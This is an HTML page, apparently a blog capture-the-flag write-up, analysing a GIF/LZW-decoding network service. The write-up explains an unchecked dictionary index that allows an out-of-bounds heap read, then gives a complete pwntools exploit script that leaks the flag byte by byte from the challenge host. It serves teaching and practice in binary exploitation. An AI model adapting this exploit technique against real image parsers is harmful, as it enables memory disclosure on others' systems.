@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+<html lang="en-us">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    <title>
+Gift | 0x3nigma
+</title>
+
+    <meta http-equiv="content-type" content="text/html; charset=utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="Your website description">
+
+<meta name="generator" content="Hugo 0.172.4">
+
+
+<link rel="canonical" href="http://localhost:1313/posts/gift/" >
+
+
+
+
+<link href="/css/style.min.66302fa6c122ab7804faa4bd6465554ac4d746c25294af622826d0445b79ab94.css" rel="stylesheet">
+
+
+
+
+</head>
+
+<body>
+
+    <div class="flexWrapper">
+        <header class="headerWrapper">
+    <div class="header">
+        <div>
+            <a class="terminal" href="/">
+                <span>0x3nigma@localhost ~ $</span>
+            </a>
+        </div>
+        <input class="side-menu" type="checkbox" id="side-menu">
+        <label class="hamb" for="side-menu"><span class="hamb-line"></span></label>
+        <nav class="headerLinks">
+            <ul>
+                
+                <li>
+                    <a href="http://localhost:1313/posts/" title="" >
+                        ~/posts</a>
+                </li>
+                
+                <li>
+                    <a href="http://localhost:1313/about/" title="" >
+                        ~/about</a>
+                </li>
+                
+                <li>
+                    <a href="http://localhost:1313/categories/" title="" >
+                        ~/categories</a>
+                </li>
+                
+            </ul>
+        </nav>
+    </div>
+</header>
+
+
+        <div class="content">
+            <main class="main">
+                
+<div class="postWrapper">
+    <h1>Gift</h1>
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+    
+
+    
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    <section class="postMetadata">
+        <dl>
+            
+            
+            
+                
+<dt>categories</dt>
+<dd><span></span>
+    <a href="/categories/x-masctf/">X-MasCTF</a><span></span>
+    <a href="/categories/binary-exploitation/">Binary Exploitation</a></dd>
+            
+            
+                <dt>published</dt>
+                 
+                 
+                 <dd><time datetime="2026-12-20">2026-12-20</time></dd>
+            
+            
+                <dt>reading time</dt>
+                <dd>7 minutes</dd>
+            
+        </dl>
+    </section>
+    
+    <div>
+        <h3 id="checking-the-protections">Checking the protections</h3>
+<p><img src="/Images/gift1.png" alt="alt"></p>
+<p>We see that all the modern protections are turned on.</p>
+<h3 id="checking-out-the-binary-in-ghidra">Checking out the binary in ghidra:</h3>
+<p><img src="/Images/gift2.png" alt="alt"></p>
+<p>From the above code in ghidra we can see that the binary allocates a region of memory on the heap and then gets the runtime
+address of the <code>puts</code> function and stores it in that memory region. It then opens the file &ldquo;flag.txt&rdquo; and stores its content right next to the previously stored <code>puts</code> address. If it fails to read the flag then it stores the string <code>flag-missing</code> there.</p>
+<p>Moving on to the next part:</p>
+<p><img src="/Images/gift3.png" alt="alt"></p>
+<p>we see that 2 regions of memory are allocated and are named as <code>suffix</code> and <code>prefix.</code> I will explain the importance of these in later parts. Then the code copies the <code>puts</code> address at an offset <code>suffix + 400</code> and copies the <code>flag</code> at <code>suffix + 416</code>. From these above snippets we can infer that the flag is already present in the runtime memory of the binary and we somehow need to read the flag from the memory.</p>
+<p>Moving forward, the binary creates a TCP socket, binds it to the configured port and starts listening for incoming connections. It uses <code>fork()</code> to handle each incoming connection in a separate child process. The child process then reads the incoming data until it receives a newline, which marks the end of the input.</p>
+<p>Moving on:
+<img src="/Images/gift5.png" alt="alt"></p>
+<p>The program then decodes the Base64 input character by character. Each character is converted into its corresponding 6-bit value, which is accumulated to reconstruct the original bytes. The decoded GIF data is stored in a global buffer(<code>gif.4</code>) for further processing. This means we have to send Base64-encoded GIF data to this binary.</p>
+<p><img src="/Images/gift4.png" alt="alt"></p>
+<p>After Base64 decoding, the program validates the GIF header. It accepts both GIF89a and GIF87a formats and checks whether the decoded data is large enough to contain the declared global color table.If these checks fail, the program rejects the input with <code>bad gif</code>.</p>
+<p>Next, after validating the GIF header and skipping the Global Color Table (if present), the program starts parsing GIF blocks.
+In GIF format, <code>! (0x21)</code> identifies an extension block. The program skips these extension blocks by reading their sub-block lengths until it encounters a zero-length terminator. The code for that is here :</p>
+<p><img src="/Images/gift6.png" alt="alt"></p>
+<p>After that, the parser then checks for an image descriptor (<code>0x2C</code>), which marks the beginning of an image frame. It skips the 9-byte Image Descriptor fields and, if a Local Color Table is present, skips that as well. After that, it reads the LZW Minimum Code Size byte and proceeds to process the image data. GIF stores image data in LZW compressed format.</p>
+<p>The program then extracts the compressed image data from its sub-blocks and concatenates them into a single <code>lzw</code> buffer. It continues reading sub-blocks until it encounters a zero-length terminator. Once the data is collected, the LZW decompression routine is initialized.</p>
+<p>Once the program has extracted all image data the program initializes the LZW decoder. The code to initialize is here :</p>
+<p><img src="/Images/gift7.png" alt="alt"></p>
+<p>In the above image :</p>
+<ul>
+<li><code>minCodeSize</code>: It is the number of bits needed to represent the initial set of pixel indices.</li>
+<li><code>clearCode</code>: A special code that resets the LZW dictionary to its initial state.</li>
+<li><code>initialCodeWidth</code>: The number of bits used to read each LZW code initially. It is minCodeSize + 1.</li>
+<li><code>startDict</code>: The first code value available for a new dictionary entry. Initially, it is clearCode + 2.</li>
+</ul>
+<p>Then the LZW decoding loop starts and it reads least-significant-bit first, as required by GIF&rsquo;s LZW format. It then handles special codes like Clear Code .
+The program then proceeds with standard LZW decompression.It uses two arrays, <code>prefix</code> and <code>suffix</code>, to reconstruct dictionary entries. The prefix array stores the previous code in a dictionary entry, while the suffix array stores its final byte. The decoder follows prefix chains and collects suffix bytes to reconstruct the original sequence.</p>
+<p>However, an edge case in the dictionary lookup logic leads to an out-of-bounds access. This is where the vulnerability lies.
+The code tells everything :</p>
+<p><img src="/Images/gift8.png" alt="alt"></p>
+<p>The issue is that <code>gifDataOffset</code> is used to index both <code>prefix</code> and <code>suffix</code>, but the program checks if <code>gifDataOffset</code> is greater than or equal to <code>clearCode</code> but fails to validate the upperbound against the next available dictionary entry. This will basically allow me to index outside the initialized dictionary, resulting in an out of bounds read. And since we already know that <code>suffix</code> contains the flag we can just read it and print it using the out-of-bounds read vulnerability.</p>
+<h3 id="exploitation">Exploitation</h3>
+<p>Before sending data , we must know how LZW expects it. The GIF decoder expects LZW codes to be packed into a continuous bitstream rather than supplied as individual integers. Also, GIF stores these codes least-significant bit first. Therefore, we need a helper function to convert our chosen LZW codes into the correct byte representation.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">pack_codes</span>(codes, width<span style="color:#f92672">=</span><span style="color:#ae81ff">9</span>):
+</span></span><span style="display:flex;"><span>    bits <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>    nbits <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>    out <span style="color:#f92672">=</span> bytearray()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> code <span style="color:#f92672">in</span> codes:
+</span></span><span style="display:flex;"><span>        bits <span style="color:#f92672">|=</span> code <span style="color:#f92672">&lt;&lt;</span> nbits
+</span></span><span style="display:flex;"><span>        nbits <span style="color:#f92672">+=</span> width
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">while</span> nbits <span style="color:#f92672">&gt;=</span> <span style="color:#ae81ff">8</span>:
+</span></span><span style="display:flex;"><span>            out<span style="color:#f92672">.</span>append(bits <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xff</span>)
+</span></span><span style="display:flex;"><span>            bits <span style="color:#f92672">&gt;&gt;=</span> <span style="color:#ae81ff">8</span>
+</span></span><span style="display:flex;"><span>            nbits <span style="color:#f92672">-=</span> <span style="color:#ae81ff">8</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> nbits:
+</span></span><span style="display:flex;"><span>        out<span style="color:#f92672">.</span>append(bits <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xff</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> bytes(out)
+</span></span></code></pre></div><p>We are using a code width = 9 as we are going to set minimum code size to 8 bits and code width is one greater than the minimum code size. We are going to set minimum code size to 8 bits so that it will allow the decoder to use 256 possible literal values(0 - 255), with 256 reserved for Clear code and 257 for End of information. That means any code greater than 257 refers to a dictionary entry. By supplying a code such as 416, we can trigger the decoder&rsquo;s vulnerable dictionary lookup before that entry has been legitimately created.</p>
+<p>Now that we can generate the LZW bitstream, we need to place it inside a valid GIF structure so that the server accepts and processes it. The <code>make_gif()</code> function constructs a minimal GIF89a image, inserts our compressed data into its image-data sub-block, and Base64-encodes the resulting GIF for submission.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">make_gif</span>(code):
+</span></span><span style="display:flex;"><span>    codes <span style="color:#f92672">=</span> [<span style="color:#ae81ff">64</span>, code]
+</span></span><span style="display:flex;"><span>    compressed <span style="color:#f92672">=</span> pack_codes(codes)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">=</span> bytes<span style="color:#f92672">.</span>fromhex(
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;474946383961&#34;</span> <span style="color:#75715e"># GIF89a</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;01000100&#34;</span> <span style="color:#75715e"># Width and height: 1x1</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;800000&#34;</span> <span style="color:#75715e"># Global color table (2 entries)</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;000000ffffff&#34;</span> <span style="color:#75715e"># Black and white palette</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;2c0000000001000100&#34;</span> <span style="color:#75715e"># Image descriptor: 1x1 at (0, 0)</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;00&#34;</span> <span style="color:#75715e"># No local color table</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;08&#34;</span> <span style="color:#75715e"># LZW minimum code size</span>
+</span></span><span style="display:flex;"><span>    )
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e"># Append compressed data as a sub-block, followed by its terminator and GIF trailer.</span>
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">+=</span> bytes([len(compressed)]) <span style="color:#f92672">+</span> compressed
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">+=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00\x3b</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> base64<span style="color:#f92672">.</span>b64encode(gif)
+</span></span></code></pre></div><p>The GIF header fields and image structure follow the GIF89a specification. To learn more about it and why the above values were used please refer to
+
+<a href="https://www.w3.org/Graphics/GIF/spec-gif89a.txt">GIF-89a</a>
+.</p>
+<p>The <code>query()</code> function establishes a connection, sends our generated GIF payload, and collects the server&rsquo;s response.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">query</span>(code):
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">with</span> remote(HOST, PORT) <span style="color:#66d9ef">as</span> io:
+</span></span><span style="display:flex;"><span>        io<span style="color:#f92672">.</span>sendline(make_gif(code))
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> io<span style="color:#f92672">.</span>recvall()
+</span></span></code></pre></div><p>The <code>leak_flag()</code> function automates the process of recovering the flag byte by byte. Since the flag is stored in the suffix array starting at offset 416, we iterate through dictionary indices beginning at that offset.
+For each index, we send a request and extract the last byte from the server&rsquo;s hexadecimal output. We stop when we encounter a null byte, which marks the end of the flag. Finally, we convert the recovered bytes into a string and print the flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_flag</span>():
+</span></span><span style="display:flex;"><span>    start <span style="color:#f92672">=</span> <span style="color:#ae81ff">416</span>
+</span></span><span style="display:flex;"><span>    max_len <span style="color:#f92672">=</span> <span style="color:#ae81ff">256</span>
+</span></span><span style="display:flex;"><span>    flag <span style="color:#f92672">=</span> bytearray()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> code <span style="color:#f92672">in</span> range(start, start <span style="color:#f92672">+</span> max_len):
+</span></span><span style="display:flex;"><span>        response <span style="color:#f92672">=</span> query(code)
+</span></span><span style="display:flex;"><span>        byte <span style="color:#f92672">=</span> int(response<span style="color:#f92672">.</span>strip()<span style="color:#f92672">.</span>splitlines()[<span style="color:#f92672">-</span><span style="color:#ae81ff">1</span>][<span style="color:#f92672">-</span><span style="color:#ae81ff">2</span>:], <span style="color:#ae81ff">16</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> byte <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>:
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">break</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        flag<span style="color:#f92672">.</span>append(byte)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    print(flag<span style="color:#f92672">.</span>decode())
+</span></span></code></pre></div><p>The entire code :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> base64
+</span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>HOST <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;gift.samurai.nu&#34;</span>
+</span></span><span style="display:flex;"><span>PORT <span style="color:#f92672">=</span> <span style="color:#ae81ff">13370</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">pack_codes</span>(codes, width<span style="color:#f92672">=</span><span style="color:#ae81ff">9</span>):
+</span></span><span style="display:flex;"><span>    bits <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>    nbits <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>    out <span style="color:#f92672">=</span> bytearray()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> code <span style="color:#f92672">in</span> codes:
+</span></span><span style="display:flex;"><span>        bits <span style="color:#f92672">|=</span> code <span style="color:#f92672">&lt;&lt;</span> nbits
+</span></span><span style="display:flex;"><span>        nbits <span style="color:#f92672">+=</span> width
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">while</span> nbits <span style="color:#f92672">&gt;=</span> <span style="color:#ae81ff">8</span>:
+</span></span><span style="display:flex;"><span>            out<span style="color:#f92672">.</span>append(bits <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xff</span>)
+</span></span><span style="display:flex;"><span>            bits <span style="color:#f92672">&gt;&gt;=</span> <span style="color:#ae81ff">8</span>
+</span></span><span style="display:flex;"><span>            nbits <span style="color:#f92672">-=</span> <span style="color:#ae81ff">8</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> nbits:
+</span></span><span style="display:flex;"><span>        out<span style="color:#f92672">.</span>append(bits <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xff</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> bytes(out)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">make_gif</span>(code):
+</span></span><span style="display:flex;"><span>    codes <span style="color:#f92672">=</span> [<span style="color:#ae81ff">64</span>, code]
+</span></span><span style="display:flex;"><span>    compressed <span style="color:#f92672">=</span> pack_codes(codes)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">=</span> bytes<span style="color:#f92672">.</span>fromhex(
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;474946383961&#34;</span> <span style="color:#75715e"># GIF89a</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;01000100&#34;</span> <span style="color:#75715e"># Width and height: 1x1</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;800000&#34;</span> <span style="color:#75715e"># Global color table (2 entries)</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;000000ffffff&#34;</span> <span style="color:#75715e"># Black and white palette</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;2c0000000001000100&#34;</span> <span style="color:#75715e"># Image descriptor: 1x1 at (0, 0)</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;00&#34;</span> <span style="color:#75715e"># No local color table</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;08&#34;</span> <span style="color:#75715e"># LZW minimum code size</span>
+</span></span><span style="display:flex;"><span>    )
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e"># Append compressed data as a sub-block, followed by its terminator and GIF trailer.</span>
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">+=</span> bytes([len(compressed)]) <span style="color:#f92672">+</span> compressed
+</span></span><span style="display:flex;"><span>    gif <span style="color:#f92672">+=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00\x3b</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> base64<span style="color:#f92672">.</span>b64encode(gif)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">query</span>(code):
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">with</span> remote(HOST, PORT) <span style="color:#66d9ef">as</span> io:
+</span></span><span style="display:flex;"><span>        io<span style="color:#f92672">.</span>sendline(make_gif(code))
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> io<span style="color:#f92672">.</span>recvall()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">leak_flag</span>():
+</span></span><span style="display:flex;"><span>    start <span style="color:#f92672">=</span> <span style="color:#ae81ff">416</span>
+</span></span><span style="display:flex;"><span>    max_len <span style="color:#f92672">=</span> <span style="color:#ae81ff">256</span>
+</span></span><span style="display:flex;"><span>    flag <span style="color:#f92672">=</span> bytearray()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> code <span style="color:#f92672">in</span> range(start, start <span style="color:#f92672">+</span> max_len):
+</span></span><span style="display:flex;"><span>        response <span style="color:#f92672">=</span> query(code)
+</span></span><span style="display:flex;"><span>        byte <span style="color:#f92672">=</span> int(response<span style="color:#f92672">.</span>strip()<span style="color:#f92672">.</span>splitlines()[<span style="color:#f92672">-</span><span style="color:#ae81ff">1</span>][<span style="color:#f92672">-</span><span style="color:#ae81ff">2</span>:], <span style="color:#ae81ff">16</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> byte <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>:
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">break</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        flag<span style="color:#f92672">.</span>append(byte)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    print(flag<span style="color:#f92672">.</span>decode())
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>leak_flag()
+</span></span></code></pre></div><p>Running the above gives us the flag :</p>
+<p><code>O24{7h3_G!F7_7h47_k33p$_0n_l34k!nG}</code></p>
+
+    </div>
+</div>
+
+            </main>
+        </div>
+
+
+        <footer class="footer">
+    
+        <span>
+            © 2026 0x3nigma, Built with
+            <a href="https://gohugo.io" class="footerLink">Hugo</a> and
+            <a href="https://github.com/LordMathis/hugo-theme-nightfall" class="footerLink">Nightfall</a> theme
+        </span>
+    
+</footer>
+    </div>
+
+</body>
+
+</html>
